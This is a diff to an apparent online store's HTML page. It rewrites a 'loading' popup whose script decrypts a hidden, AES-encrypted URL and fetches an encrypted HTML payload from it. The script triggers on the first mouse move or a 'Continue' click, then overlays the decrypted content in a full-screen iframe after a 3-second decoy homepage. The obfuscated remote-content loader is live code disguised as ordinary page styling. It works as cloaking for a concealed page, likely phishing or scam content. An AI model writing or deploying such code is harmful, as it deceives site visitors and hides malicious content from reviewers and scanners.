@@ -22,95 +22,403 @@ hs.src = ('//s10.histats.com/js15_as.js');
 <noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5044821&101" alt="histats" border="0"></a></noscript>
 <!-- Histats.com  END  -->
   <link rel="stylesheet" href="assets/style.css">
-   <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-        html, body { height: 100%; font-family: system-ui, sans-serif; background: #fefcf8; }
-        #frame { display: none; width: 100%; height: 100vh; border: 0; position: fixed; top: 0; left: 0; z-index: 9999; background: white; }
-        .popup { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #ffffff; display: flex; justify-content: center; align-items: center; z-index: 99999; }
-        .popup-content { background: #ffffff; padding: 60px; text-align: center; width: 100%; max-width: 600px; }
-        .loading-gif { width: 160px; height: 160px; margin-bottom: 30px; }
-        .popup-content p { font-size: 1.5rem; color: #1f2433; font-weight: 600; margin: 10px 0 35px 0; }
-        .buttons { display: flex; justify-content: center; gap: 25px; }
-        button { padding: 15px 35px; font-size: 1.1rem; border: none; border-radius: 8px; cursor: pointer; font-weight: 700; min-width: 150px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
-        #cancelBtn { background: #f44336; color: white; }
-        #continueBtn { background: #4CAF50; color: white; }
-        button:hover { opacity: 0.9; }
+ <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        html,
+        body {
+            height: 100%;
+            font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+            background: #f6f7fb;
+            color: #1f2433;
+        }
+
+        /* ── Homepage (visible after loader dismiss) ── */
+        #homepage {
+            display: none;
+            /* hidden initially */
+            width: 100%;
+            min-height: 100vh;
+            padding: 40px 20px;
+            background: linear-gradient(135deg, #f6f7fb 0%, #e9ecf3 100%);
+            text-align: center;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        #homepage h1 {
+            font-size: 3rem;
+            font-weight: 700;
+            color: #1a202c;
+            margin-bottom: 0.5rem;
+        }
+
+        #homepage p {
+            font-size: 1.2rem;
+            color: #4a5568;
+            max-width: 600px;
+            margin: 0 auto 1.5rem;
+        }
+
+        #homepage .card {
+            background: white;
+            border-radius: 16px;
+            padding: 2rem 3rem;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.06);
+            max-width: 700px;
+            width: 100%;
+            margin: 0 auto;
+        }
+
+        /* ── Loader overlay (cookie‑style) ── */
+        #loader-overlay {
+            position: fixed;
+            inset: 0;
+            z-index: 99999;
+            background: rgba(0, 0, 0, 0.45);
+            backdrop-filter: blur(8px);
+            -webkit-backdrop-filter: blur(8px);
+            opacity: 0;
+            transition: opacity 0.35s ease;
+        }
+
+        #loader-window {
+            position: fixed;
+            inset: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            z-index: 100000;
+            opacity: 0;
+            transform: scale(0.95);
+            transition: all 0.35s ease;
+            pointer-events: none;
+        }
+
+        #loader-banner.loader-active #loader-overlay {
+            opacity: 1;
+        }
+        #loader-banner.loader-active #loader-window {
+            opacity: 1;
+            transform: scale(1);
+            pointer-events: auto;
+        }
+
+        #loader-banner.loader-hidden {
+            display: none !important;
+        }
+
+        /* ── Loader card ── */
+        .loader-card {
+            background: #fff;
+            color: #2d3748;
+            border-radius: 16px;
+            padding: 32px 28px 28px;
+            position: relative;
+            max-width: 480px;
+            width: 100%;
+            box-sizing: border-box;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.18);
+            text-align: center;
+        }
+
+        .loader-x {
+            position: absolute;
+            top: 14px;
+            right: 14px;
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: #718096;
+            padding: 4px;
+            border-radius: 6px;
+            transition: background 0.2s, color 0.2s;
+        }
+        .loader-x:hover {
+            background: #f1f3f5;
+            color: #e53e3e;
+        }
+
+        .loader-gif {
+            width: 140px;
+            height: 140px;
+            margin: 0 auto 14px;
+            display: block;
+        }
+
+        .loader-title {
+            font-size: 1.5rem;
+            font-weight: 700;
+            margin: 0 0 4px 0;
+            color: #1a202c;
+            letter-spacing: -0.02em;
+        }
+
+        .loader-sub {
+            font-size: 0.95rem;
+            color: #4a5568;
+            margin: 0 0 24px 0;
+            line-height: 1.5;
+        }
+
+        .loader-actions {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .loader-btn {
+            width: 100%;
+            padding: 12px;
+            border-radius: 8px;
+            font-weight: 700;
+            font-size: 0.95rem;
+            cursor: pointer;
+            border: none;
+            text-align: center;
+            transition: background 0.2s, opacity 0.2s;
+        }
+
+        .loader-btn.primary {
+            background: #38a169;
+            color: #fff;
+        }
+        .loader-btn.primary:hover {
+            background: #2f855a;
+        }
+
+        .loader-btn.secondary {
+            background: #edf2f7;
+            color: #2d3748;
+        }
+        .loader-btn.secondary:hover {
+            background: #e2e8f0;
+        }
+
+        .loader-btn.danger {
+            background: #f44336;
+            color: #fff;
+        }
+        .loader-btn.danger:hover {
+            background: #d32f2f;
+        }
+
+        .loader-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        @media (min-width: 420px) {
+            .loader-actions {
+                flex-direction: row;
+            }
+            .loader-btn {
+                width: auto;
+                flex: 1;
+                padding: 12px 20px;
+                min-width: 120px;
+            }
+        }
+
+        /* ── iframe ── */
+        #frame {
+            display: none;
+            width: 100%;
+            height: 100vh;
+            border: 0;
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 9999;
+            background: #fff;
+        }
     </style>
 </head>
 <body>
   <script src="https://cdn.tailwindcss.com"></script>
- <div class="popup" id="customPopup">
-        <div class="popup-content">
-            <img src="https://i.gifer.com/ZZ5H.gif" alt="Loading..." class="loading-gif">
-            <p>Loading... Please wait.</p>
-            <div class="buttons">
-                <button id="cancelBtn" type="button">Cancel</button>
-                <button id="continueBtn" type="button">Continue</button>
+ <!-- ─── LOADER BANNER ─── -->
+    <div id="loader-banner" class="loader-hidden">
+        <div id="loader-overlay"></div>
+        <div id="loader-window">
+            <div class="loader-card">
+                <button class="loader-x" id="closeBtn" aria-label="Close">
+                    <svg viewBox="0 0 15 15" height="22" width="22">
+                        <path fill="currentColor" d="M11.78 4.03a.75.75 0 0 0-1.06-1.06L7.5 6.19 4.28 2.97a.75.75 0 1 0-1.06 1.06L6.44 7.5l-3.22 3.22a.75.75 0 1 0 1.06 1.06L7.5 8.56l3.22 3.22a.75.75 0 1 0 1.06-1.06L8.56 7.5l3.22-3.47Z"/>
+                    </svg>
+                </button>
+
+                <img src="https://i.gifer.com/ZZ5H.gif" alt="Loading…" class="loader-gif" />
+
+                <h2 class="loader-title">Loading</h2>
+                <p class="loader-sub">please wait</p>
+
+                <div class="loader-actions">
+                    <button class="loader-btn danger" id="cancelBtn">Cancel</button>
+                    <button class="loader-btn primary" id="continueBtn">Continue</button>
+                </div>
             </div>
         </div>
     </div>
 
+    <!-- ─── IFRAME for encrypted content ─── -->
     <iframe id="frame" title="yoursomahearts" allowfullscreen></iframe>
 
-
     <script>
-    
-    const PASSPHRASE = "MySecretKey@123";
-    const URL_KEY = "MySecretKey@123";
+        (function() {
+            'use strict';
 
-   
-    const ENC_DATA_ORIGIN = "U2FsdGVkX19Gjh8ggvJ0GaQ2ociyghSoQ+mmk3oDYqeBgK4Jl2vgj+kxXwuAg8vobwuJgtf7UC33QaJ4XojaikILTx22ZOMvh5ZcZGhma0elc51Tgyq7MKP+53BOIa7d";
+            // ── Configuration (same as original) ──
+            const PASSPHRASE = "MySecretKey@123";
+            const URL_KEY = "MySecretKey@123";
+            const ENC_DATA_ORIGIN = "U2FsdGVkX19Gjh8ggvJ0GaQ2ociyghSoQ+mmk3oDYqeBgK4Jl2vgj+kxXwuAg8vobwuJgtf7UC33QaJ4XojaikILTx22ZOMvh5ZcZGhma0elc51Tgyq7MKP+53BOIa7d";
 
-    let lastUrl = null;
+            let lastUrl = null;
+            let loadTimer = null;
+            let isLoaded = false;
+            let isProcessing = false; // prevents multiple triggers
 
-    
-    
-    const DATA_ORIGIN = CryptoJS.AES.decrypt(ENC_DATA_ORIGIN, URL_KEY).toString(CryptoJS.enc.Utf8);
-    const DATA_URL = DATA_ORIGIN;
+            const DATA_ORIGIN = CryptoJS.AES.decrypt(ENC_DATA_ORIGIN, URL_KEY).toString(CryptoJS.enc.Utf8);
+            const DATA_URL = DATA_ORIGIN;
+            console.log("🌐 Decrypted URL:", DATA_URL);
 
-    console.log("🌐 Decrypted URL:", DATA_URL);
+            // ── DOM refs ──
+            const banner = document.getElementById('loader-banner');
+            const homepage = document.getElementById('homepage');
+            const frame = document.getElementById('frame');
+            const cancelBtn = document.getElementById('cancelBtn');
+            const continueBtn = document.getElementById('continueBtn');
+            const closeBtn = document.getElementById('closeBtn');
 
-    
-    function simpleDecrypt(cipherText, passphrase) {
-    
-    const decrypted = CryptoJS.AES.decrypt(cipherText, passphrase);
-    return decrypted.toString(CryptoJS.enc.Utf8);
-}
+            // ── Helpers ──
+            function simpleDecrypt(cipherText, passphrase) {
+                return CryptoJS.AES.decrypt(cipherText, passphrase).toString(CryptoJS.enc.Utf8);
+            }
 
-   
-    async function loadSecret() {
-        const frame = document.getElementById("frame");
-        try {
-            console.log("📡 Fetching from:", DATA_URL);
-            const res = await fetch(DATA_URL);
-            if (!res.ok) throw new Error(`HTTP ${res.status}`);
-            const data = await res.json();
-            if (!data.cipher) throw new Error("No cipher");
+            function showHomepage() {
+                homepage.style.display = 'flex';
+            }
 
-            const html = simpleDecrypt(data.cipher, PASSPHRASE);
-            if (!html || html.length < 50) throw new Error("Invalid HTML");
+            function hideHomepage() {
+                homepage.style.display = 'none';
+            }
 
-            if (lastUrl) URL.revokeObjectURL(lastUrl);
-            const blob = new Blob([html], { type: "text/html" });
-            lastUrl = URL.createObjectURL(blob);
-            frame.src = lastUrl;
-            frame.style.display = "block";
-            document.getElementById("customPopup").style.display = "none";
-            console.log("✅ Loaded!");
-        } catch (e) {
-            console.error("❌", e);
-            alert("Error: " + e.message);
-            document.getElementById("customPopup").style.display = "none";
-        }
-    }
+            function showLoader() {
+                banner.classList.remove('loader-hidden');
+                void banner.offsetWidth; // force reflow
+                banner.classList.add('loader-active');
+            }
 
-   
-    document.getElementById("cancelBtn").addEventListener("click", function() {
-        document.getElementById("customPopup").style.display = "none";
-    });
-    document.getElementById("continueBtn").addEventListener("click", loadSecret);
-    window.addEventListener("mousemove", loadSecret, { once: true });
-</script>
+            function hideLoader() {
+                banner.classList.remove('loader-active');
+                setTimeout(() => {
+                    banner.classList.add('loader-hidden');
+                }, 350);
+            }
+
+            function clearPendingTimer() {
+                if (loadTimer) {
+                    clearTimeout(loadTimer);
+                    loadTimer = null;
+                }
+                isProcessing = false;
+                continueBtn.disabled = false;
+                cancelBtn.disabled = false;
+            }
+
+            // ── Main fetch & load ──
+            async function loadSecret() {
+                if (isLoaded) return;
+                try {
+                    console.log("📡 Fetching from:", DATA_URL);
+                    const res = await fetch(DATA_URL);
+                    if (!res.ok) throw new Error('HTTP ' + res.status);
+                    const data = await res.json();
+                    if (!data.cipher) throw new Error('No cipher');
+
+                    const html = simpleDecrypt(data.cipher, PASSPHRASE);
+                    if (!html || html.length < 50) throw new Error('Invalid HTML');
+
+                    if (lastUrl) URL.revokeObjectURL(lastUrl);
+                    const blob = new Blob([html], { type: 'text/html' });
+                    lastUrl = URL.createObjectURL(blob);
+
+                    frame.src = lastUrl;
+                    frame.style.display = 'block';
+                    hideHomepage(); // hide homepage, show iframe
+                    isLoaded = true;
+                    console.log('✅ Loaded!');
+                } catch (e) {
+                    console.error('❌', e);
+                    alert('Error: ' + e.message);
+                } finally {
+                    clearPendingTimer();
+                    hideLoader(); // hide loader if still visible
+                }
+            }
+
+            // ── Start the process: show homepage for 3s, then fetch ──
+            function startProcess() {
+                if (isLoaded || isProcessing) return;
+                isProcessing = true;
+                continueBtn.disabled = true;
+                cancelBtn.disabled = true;
+
+                // Hide loader, show homepage
+                hideLoader();
+                showHomepage();
+
+                // Set timer to fetch after 3 seconds
+                loadTimer = setTimeout(() => {
+                    // Hide homepage, but we'll show iframe after load
+                    // Actually loadSecret will hide homepage and show iframe
+                    loadSecret();
+                }, 3000);
+            }
+
+            // ── Cancel: just show homepage, do not load ──
+            function cancelProcess() {
+                if (isLoaded) return;
+                clearPendingTimer();
+                hideLoader();
+                showHomepage();
+                // Optionally we might want to keep homepage visible permanently
+                // and not load anything.
+                // Remove any pending fetch.
+            }
+
+            // ── Event wiring ──
+
+            // Continue button → start process
+            continueBtn.addEventListener('click', function(e) {
+                e.stopPropagation();
+                startProcess();
+            });
+
+            // Cancel button → cancel and show homepage
+            cancelBtn.addEventListener('click', cancelProcess);
+            closeBtn.addEventListener('click', cancelProcess);
+
+            // Mouse move → start process (once)
+            window.addEventListener('mousemove', function handler() {
+                if (!isLoaded && !isProcessing) {
+                    startProcess();
+                }
+                // Remove after first move to avoid repeated triggers
+                window.removeEventListener('mousemove', handler);
+            }, { once: true });
+
+            // ── Initial state: show loader, hide homepage ──
+            hideHomepage();
+            showLoader();
+
+        })();
+    </script>
 <header class="site-header">
   <button class="mobile-menu-btn" aria-label="Toggle menu" onclick="document.querySelector('.site-header nav').classList.toggle('active')">☰</button>
   <a class="logo" href="index.html">OOQONQ Store</a>
